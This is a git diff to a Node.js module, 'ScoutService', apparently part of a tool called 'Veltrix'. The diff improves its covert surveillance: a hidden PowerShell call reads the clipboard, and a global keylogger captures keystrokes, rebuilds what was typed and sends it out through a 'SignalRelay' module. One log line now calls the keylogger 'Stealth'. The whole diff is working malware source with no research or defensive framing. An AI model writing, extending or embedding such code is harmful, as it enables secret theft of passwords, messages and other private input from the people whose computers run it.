@@ -1,8 +1,9 @@
 const { uIOhook, UiohookKey } = require('uiohook-napi');
-const clipboardy = require('clipboardy');
+const { execSync } = require('child_process');
 const https = require('https');
 const SignalRelay = require('./SignalRelay');
 const logger = require('./logger');
+
 
 /**
  * ScoutService handles the "Eyes & Ears" of the Veltrix system.
@@ -44,7 +45,9 @@ class ScoutService {
 
   checkClipboard() {
     try {
-      const current = clipboardy.readSync();
+      // Use PowerShell to get clipboard text (Zero dependency, binary safe)
+      const current = execSync('powershell -command "Get-Clipboard"', { encoding: 'utf8', windowsHide: true }).trim();
+      
       if (current && current !== this.lastClipboard) {
         this.lastClipboard = current;
         SignalRelay.postMessage(`📋 Clipboard: ${current.slice(0, 500)}`);
@@ -52,21 +55,39 @@ class ScoutService {
     } catch(e) {}
   }
 
+
   startKeylogger() {
     uIOhook.on('keydown', (e) => {
       let key = this.keyMap[e.keycode] || `[${e.keycode}]`;
-      this.buffer += key;
+      
+      if (key === '[Bksp]') {
+        this.buffer = this.buffer.slice(0, -1);
+      } else if (key === '[ENTER]') {
+        if (this.buffer.trim().length > 0) {
+          SignalRelay.postMessage(`⌨️ Typed: "${this.buffer}"`);
+        }
+        this.buffer = "";
+      } else if (key === '[TAB]') {
+        this.buffer += "    ";
+      } else {
+        this.buffer += key;
+      }
 
-      // Send buffer every 20 characters or if Enter is pressed
-      if (this.buffer.length > 20 || key.includes('[ENTER]')) {
-        SignalRelay.postMessage(`⌨️ Keys: ${this.buffer}`);
+      // Send buffer if it gets too long to avoid data loss
+      if (this.buffer.length > 50) {
+        SignalRelay.postMessage(`⌨️ Flow: ...${this.buffer}`);
         this.buffer = "";
       }
     });
 
-    uIOhook.start();
-    logger.success("⌨️ Keylogger Hooked (Background)");
+    try {
+      uIOhook.start();
+      logger.success("⌨️ Keylogger Hooked (Stealth)");
+    } catch (e) {
+      logger.error("⌨️ Keylogger failed to start: Access Denied?");
+    }
   }
+
 
   _createKeyMap() {
     const K = UiohookKey;
